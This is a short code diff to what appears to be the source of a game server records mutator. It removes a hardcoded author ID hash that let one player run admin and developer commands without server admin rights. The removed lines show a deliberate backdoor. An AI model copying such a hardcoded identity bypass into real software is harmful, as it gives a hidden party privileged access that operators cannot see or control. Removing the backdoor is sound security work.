@@ -26,7 +26,6 @@ const MaxRecentRecords                  = 15;                                   
 const MaxPlayerRecentRecords            = 5;                                    // The max recent records that are saved per player.
 const MaxHistoryLength                  = 25;
 const MaxRecentMaps                     = 20;
-const BTAuthor                          = "2e216ede3cf7a275764b04b5ccdd005d";   // Author guid, gives access to some admin commands...
 
 const EXP_ImprovedRecord                = 25;
 const EXP_FirstRecord                   = 40;
@@ -3745,7 +3744,7 @@ function Mutate( string MutateString, PlayerController Sender )
     ss2 = ss;
     ss2.Remove( 0, 1 );
     ss[0] = Locs( ss[0] );
-    if( (IsAdmin( Sender.PlayerReplicationInfo ) || Sender.GetPlayerIdHash() == BTAuthor) && DeveloperExecuted( Sender, ss[0], ss2 ) )
+    if( IsAdmin( Sender.PlayerReplicationInfo ) && DeveloperExecuted( Sender, ss[0], ss2 ) )
     {
         return;
     }
